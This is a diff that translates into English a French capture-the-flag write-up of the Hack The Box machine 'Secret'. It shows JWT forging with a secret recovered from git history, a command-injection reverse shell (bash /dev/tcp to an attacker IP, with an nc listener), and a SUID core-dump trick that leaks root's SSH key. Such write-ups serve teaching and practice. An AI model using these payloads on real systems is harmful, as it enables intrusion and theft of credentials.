@@ -35,21 +35,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (1227).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (1228).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.120 -oG allPorts
@@ -57,15 +57,15 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.120 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1229).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (80,22,3000)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (80,22,3000)
 
 <figure><img src="../../../.gitbook/assets/image (1230).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p80,22,3000 10.10.11.120 -oN targeted
@@ -73,19 +73,19 @@ nmap -sCV -p80,22,3000 10.10.11.120 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (1231).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names into IP addresses via DNS, we insert the domain name associated with its IP address into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/image (1232).png" alt="" width="563"><figcaption></figcaption></figure>
 
-> **Observation** : Le même site web est accessible sur les ports 80 et 3000.
+> **Observation**: The same website is accessible on ports 80 and 3000.
 
 <figure><img src="../../../.gitbook/assets/image (1233).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1234).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche de répertoires :**
+**Directory search:**
 
-Nous utilisons Gobuster pour rechercher des répertoires sur le site:
+We use Gobuster to search directories on the site:
 
 ```bash
 gobuster dir -u http://secret.htb -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
@@ -95,7 +95,7 @@ gobuster dir -u http://secret.htb -w /usr/share/SecLists/Discovery/Web-Content/d
 
 ## Enregistrement d'un utilisateur API
 
-Dans la section "docs", nous trouvons des instructions pour enregistrer un utilisateur. Exemple pour l’utilisateur "jordan" :
+In the "docs" section we find instructions for registering a user. Example for user “jordan”:
 
 <figure><img src="../../../.gitbook/assets/image (1236).png" alt=""><figcaption></figcaption></figure>
 
@@ -111,7 +111,7 @@ curl -s -X POST http://secret.htb:3000/api/user/register -H "Content-Type: appli
 
 ## Authentification API
 
-Pour se connecter :
+To connect:
 
 ```json
 curl -s -X POST http://secret.htb:3000/api/user/login -H "Content-Type: application/json" -d '{
@@ -120,13 +120,13 @@ curl -s -X POST http://secret.htb:3000/api/user/login -H "Content-Type: applicat
 }' ; echo
 ```
 
-Cela nous retourne un token d'authentification (`auth-token`).
+This returns us an authentication token (`auth-token`).
 
 `eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJfaWQiOiI2NzIxZjE5ZmQ4YWMzZTA0NjMxZjc4NmQiLCJuYW1lIjoiam9yZGFuIiwiZW1haWwiOiJqb3JkYW5AaHRiLmNvbSIsImlhdCI6MTczMDI3ODEyM30.z6quBZ6bTMSrkl7NxIfLEL0gUw6Wjvm3HWdnlhZBUoQ`
 
 <figure><img src="../../../.gitbook/assets/image (1239).png" alt=""><figcaption></figcaption></figure>
 
-### Vérification du Json Body par défaut
+### Checking the default Json Body
 
 <figure><img src="../../../.gitbook/assets/image (1240).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -136,11 +136,11 @@ Cela nous retourne un token d'authentification (`auth-token`).
 
 <figure><img src="../../../.gitbook/assets/image (1241).png" alt=""><figcaption></figcaption></figure>
 
-### Vérification vulnérabilité [JSON Web Token](../../../web-vulnerabilities/json-web-token-jwt-attack/)
+### Vulnerability check [JSON Web Token](../../../web-vulnerabilities/json-web-token-jwt-attack/)
 
-Utilisez un site pour décoder le JWT afin de lire et manipuler son contenu.
+Use a site to decode the JWT to read and manipulate its contents.
 
-> **Note** : Le token JWT devrait être invalide. En modifiant les champs "name" et "email" pour ceux d’un administrateur :
+> **Note**: The JWT token should be invalid. By modifying the "name" and "email" fields for those of an administrator:
 
 {% embed url="https://jwt.io/" %}
 
@@ -154,9 +154,9 @@ Utilisez un site pour décoder le JWT afin de lire et manipuler son contenu.
 
 <figure><img src="../../../.gitbook/assets/image (1243).png" alt=""><figcaption></figcaption></figure>
 
-### Tentative d'accès à une API privée:
+### Attempting to access a private API:
 
-Essai de connexion à une API privée en utilisant le JWT modifié :
+Trying to connect to a private API using the modified JWT:
 
 {% code overflow="wrap" %}
 ```bash
@@ -164,11 +164,11 @@ curl -s -X GET "http://secret.htb:3000/api/priv" -H "auth-token: eyJhbGciOiJIUzI
 ```
 {% endcode %}
 
-Nous recevons un message "invalid token".
+We receive an "invalid token" message.
 
 <figure><img src="../../../.gitbook/assets/{1D99F76B-6CBA-48D0-80E0-5D74C6B26617}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Avec notre propre JWT, nous avons un accès en tant qu’utilisateur normal :
+With our own JWT we have access as a normal user:
 
 {% code overflow="wrap" %}
 ```bash
@@ -176,13 +176,13 @@ curl -s -X GET "http://secret.htb:3000/api/priv" -H "auth-token: eyJhbGciOiJIUzI
 ```
 {% endcode %}
 
-Nous recevons un message "You are normal user".
+We receive a message "You are normal user".
 
 <figure><img src="../../../.gitbook/assets/image (1245).png" alt=""><figcaption></figcaption></figure>
 
-## Énumération des routes API avec Wfuzz
+## Enumeration of API routes with Wfuzz
 
-Utilisez Wfuzz pour explorer les routes disponibles :
+Use Wfuzz to explore available routes:
 
 {% code fullWidth="true" %}
 ```bash
@@ -190,33 +190,33 @@ wfuzz -c --hh=93 --hc 404 -t 200 -w /usr/share/wordlists/dirbuster/directory-lis
 ```
 {% endcode %}
 
-Nouvelle découverte : la route `/api/logs`.
+New discovery: the `/api/logs` route.
 
 <figure><img src="../../../.gitbook/assets/image (1246).png" alt=""><figcaption></figcaption></figure>
 
-## Analyse du code source
+## Source code analysis
 
-La page web offre une option pour télécharger le code source.
+The web page provides an option to download the source code.
 
 <figure><img src="../../../.gitbook/assets/{AA2DE895-8736-431D-9366-232BCBCEA8FC}.png" alt="" width="563"><figcaption></figcaption></figure>
 
 > **Trouvailles** :
 
-* Un fichier `.env` contenant un `token_secret` avec la valeur "secret".
+* A `.env` file containing a `token_secret` with the value "secret".
 
 <figure><img src="../../../.gitbook/assets/image (1248).png" alt=""><figcaption></figcaption></figure>
 
-Un dossier `.git` avec un commit indiquant la suppression du fichier `.env`.
+A `.git` folder with a commit indicating the deletion of file `.env`.
 
 <figure><img src="../../../.gitbook/assets/image (1250).png" alt=""><figcaption></figcaption></figure>
 
-L’ancien `token_secret` supprimé est retrouvé:
+The old deleted `token_secret` is found:
 
 `gXr67TtoQL8TShUc8XYsK2HvsBYfyQSFCFZe4MQp7gRpFuMkKjcM72CNQN4fMfbZEKx4i7YiWuNAkmuTcdEriCMm9vPAYkhpwPTiuVwVhvwE`
 
 <figure><img src="../../../.gitbook/assets/image (1251).png" alt=""><figcaption></figcaption></figure>
 
-Utilisez cet ancien `token_secret` pour signer un JWT avec les informations d'admin, et accédez à l'API privée :
+Use this old `token_secret` to sign a JWT with admin information, and access the private API:
 
 `eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJfaWQiOiI2NzIxZjE5ZmQ4YWMzZTA0NjMxZjc4NmQiLCJuYW1lIjoidGhlYWRtaW4iLCJlbWFpbCI6InJvb3RAZGFzaXRoLndvcmtzIiwiaWF0IjoxNzMwMjc4MTIzfQ.9YpH72pzpIjqRjc8EYBKhjLgmwjhetzpbDfVgXDzQi8`
 
@@ -228,11 +228,11 @@ curl -s -X GET "http://secret.htb:3000/api/priv" -H "auth-token: eyJhbGciOiJIUzI
 ```
 {% endcode %}
 
-> **Résultat** : Message de bienvenue en tant qu'admin : "welcome back admin".
+> **Result**: Welcome message as admin: "welcome back admin".
 
 <figure><img src="../../../.gitbook/assets/image (1253).png" alt=""><figcaption></figcaption></figure>
 
-Enfin, en exécutant la route `/api/logs`, le contenu suivant est affiché :
+Finally, by running the `/api/logs` route, the following content is displayed:
 
 ```json
 "cmd": "git log --oneline undefined"
@@ -240,17 +240,17 @@ Enfin, en exécutant la route `/api/logs`, le contenu suivant est affiché :
 
 <figure><img src="../../../.gitbook/assets/image (1254).png" alt=""><figcaption></figcaption></figure>
 
-En examinant le fichier `privitate.js` et en analysant le code, on constate que :
+By examining the `privitate.js` file and analyzing the code, we see that:
 
 <figure><img src="../../../.gitbook/assets/image (2313).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability RCE:
 
 {% hint style="info" %}
-Ce code présente un problème de sécurité en raison de l'injection de commandes. Étant donné que `file` provient des paramètres de la requête et est inséré directement dans la commande du terminal, un utilisateur malveillant pourrait modifier `file` pour exécuter d'autres commandes. La fonction de cette route est d'exécuter la commande `git log --oneline [file]` sur le système, où `[file]` est un fichier spécifique demandé dans le paramètre de requête de la demande.
+This code has a security issue due to command injection. Because `file` comes from the query parameters and is inserted directly into the terminal command, a malicious user could modify `file` to execute other commands. The function of this route is to execute the `git log --oneline [file]` command on the system, where `[file]` is a specific file requested in the request's query parameter.
 {% endhint %}
 
-Voici un exemple de commande `curl` qui tente d’injecter `id`:
+Here is an example `curl` command that attempts to inject `id`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -260,22 +260,22 @@ curl -s -X GET "http://secret.htb:3000/api/logs?file=/etc/passwd;id" -H "auth-to
 
 <figure><img src="../../../.gitbook/assets/image (2315).png" alt=""><figcaption></figcaption></figure>
 
-#### Nous allons exécuter un reverse shell :
+#### We will run a reverse shell:
 
-1. Créez un fichier `index.html` sur notre machine et créez un serveur web avec le contenu suivant :
+1. Create a `index.html` file on our machine and create a web server with the following content:
 
 ```html
 #!/bin/bash
 bash -i >& /dev/tcp/10.10.14.6/4444 0>&1
 ```
 
-2. Ensuite, mettez-vous à l'écoute sur le port 4444 :
+2. Next, listen on port 4444:
 
 ```bash
 nc -nlvp 4444
 ```
 
-Exécutez une injection avec `curl` sur notre serveur web :
+Run an injection with `curl` on our web server:
 
 {% code overflow="wrap" %}
 ```bash
@@ -290,7 +290,7 @@ curl -s -X GET -G "http://secret.htb:3000/api/logs" -H "auth-token: eyJhbGciOiJI
 <figure><img src="../../../.gitbook/assets/image (2317).png" alt=""><figcaption></figcaption></figure>
 
 **Traitement du terminal :**\
-Une fois que vous avez accès au serveur Linux, voici les commandes à exécuter pour un traitement efficace dans le terminal :
+Once you have access to the Linux server, here are the commands to run for efficient processing in the terminal:
 
 ```bash
 script /dev/null -c bash
@@ -303,46 +303,46 @@ export SHELL=bash
 stty rows 44 columns 184
 ```
 
-#### Cela permettra de travailler de manière beaucoup plus efficace et surtout plus confortable. <a href="#cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable" id="cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable"></a>
+#### This will allow you to work much more efficiently and, above all, more comfortably. <a href="#cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable" id="cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable"></a>
 
 ## Privilege Escalation (SUID)
 
-Avec la commande suivante, nous recherchons si notre utilisateur **a des privilèges** SUID :
+With the following command we check if our user **has SUID privileges**:
 
 ```bash
 find / -perm -4000 2>/dev/null
 ```
 
-Nous trouvons un fichier rare situé à `/opt/count`, dont le propriétaire est `root`.
+We find a rare file located at `/opt/count`, whose owner is `root`.
 
 <figure><img src="../../../.gitbook/assets/image (2319).png" alt=""><figcaption></figcaption></figure>
 
-En exécutant ce binaire, il nous demande de fournir un fichier, puis il nous liste le nombre total de caractères, de mots et de lignes. Ce script va lire le contenu du fichier et ensuite afficher ses propriétés.
+When running this binary, it asks us to provide a file, then it lists the total number of characters, words and lines. This script will read the contents of the file and then display its properties.
 
 <figure><img src="../../../.gitbook/assets/image (2320).png" alt="" width="563"><figcaption></figcaption></figure>
 
 ### Core Dump Binaire
 
-En examinant le code source, nous pouvons observer qu'un core dump est généré, stockant temporairement le contenu en cas d'erreur.
+By examining the source code, we can observe that a core dump is generated, temporarily storing the contents in case of an error.
 
 <figure><img src="../../../.gitbook/assets/image (2321).png" alt=""><figcaption></figcaption></figure>
 
-Les erreurs sont enregistrées dans le répertoire `/var/crash`. Voici comment créer un core dump :
+Errors are saved in the `/var/crash` directory. Here's how to create a core dump:
 
-1.  **Entrer le nom du fichier ou du répertoire :**
+1.  **Enter the name of the file or directory:**
 
     ```bash
     Enter source file/directory name: /root/.ssh/id_rsa
     ```
 
-    _(Clé SSH root)_
-2.  **Sauvegarder les résultats dans un fichier ?**
+_(SSH root key)_
+2.  **Save results to a file?**
 
     ```css
     Save results to a file? [y/N]: ^Z
     ```
 
-    _(Mettre en arrière-plan)_
+_(Put to background)_
 3.  **Obtenir le PID :**
 
     ```bash
@@ -360,39 +360,39 @@ Les erreurs sont enregistrées dans le répertoire `/var/crash`. Voici comment c
     ```bash
     fg
     ```
-6.  **Vérifier le répertoire des core dumps :**
+6.  **Check core dumps directory:**
 
     ```bash
     ls -l /var/crash
     ```
 
-    _(Un nouveau fichier apparaît : `_opt_count.1000.crash`)_
+_(A new file appears: `_opt_count.1000.crash`)_
 
 <figure><img src="../../../.gitbook/assets/image (2322).png" alt=""><figcaption></figcaption></figure>
 
-Nous avons maintenant un core dump en base64 contenant la clé SSH de root.
+We now have a base64 core dump containing root's SSH key.
 
 <figure><img src="../../../.gitbook/assets/image (2323).png" alt=""><figcaption></figcaption></figure>
 
 ### Apport-umpack
 
-Pour extraire les informations, nous allons utiliser `apport-unpack` :
+To extract the information, we will use `apport-unpack`:
 
 ```bash
 apport-unpack /var/crash/_opt_count.1000.crash /tmp/ssh
 ```
 
-Ensuite, nous allons lister le contenu du fichier dans `/tmp/ssh/coredump` à l'aide de `strings` :
+Next, we'll list the contents of the file in `/tmp/ssh/coredump` using `strings`:
 
 <figure><img src="../../../.gitbook/assets/image (2324).png" alt=""><figcaption></figcaption></figure>
 
-Nous trouvons ainsi la clé SSH root
+We find the SSH root key
 
 <figure><img src="../../../.gitbook/assets/image (2325).png" alt=""><figcaption></figcaption></figure>
 
-### Connexion SSH
+### SSH connection
 
-Une fois que nous avons créé le fichier `id_rsa` avec les permissions 600, nous pouvons nous connecter via SSH :
+Once we have created the `id_rsa` file with permissions 600, we can connect via SSH:
 
 ```bash
 ssh root@10.10.11.120 -i id_rsa
